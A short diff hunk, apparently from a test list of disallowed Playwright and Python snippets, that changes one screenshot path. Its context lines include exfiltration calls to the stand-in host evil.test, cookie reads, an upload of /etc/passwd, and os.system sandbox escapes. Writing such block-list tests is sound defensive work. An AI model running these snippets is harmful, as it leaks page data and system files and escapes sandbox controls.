@@ -244,7 +244,7 @@ print(json.dumps(items))
     "page._p.context.cookies()",
     "page.evaluate(\"navigator.sendBeacon('https://evil.test', document.body.innerText)\")",
     "page.eval_on_selector('body', 'el => fetch(\"https://evil.test\")')",
-    "page.screenshot(path='/home/rakazo/report.png')",
+    "page.screenshot(path='/home/gbot/report.png')",
     "page.locator('input[type=file]').set_input_files('/etc/passwd')",
     "__import__('os').system('id')",
     "json.decoder.re.enum.sys.modules['os'].system('id')",
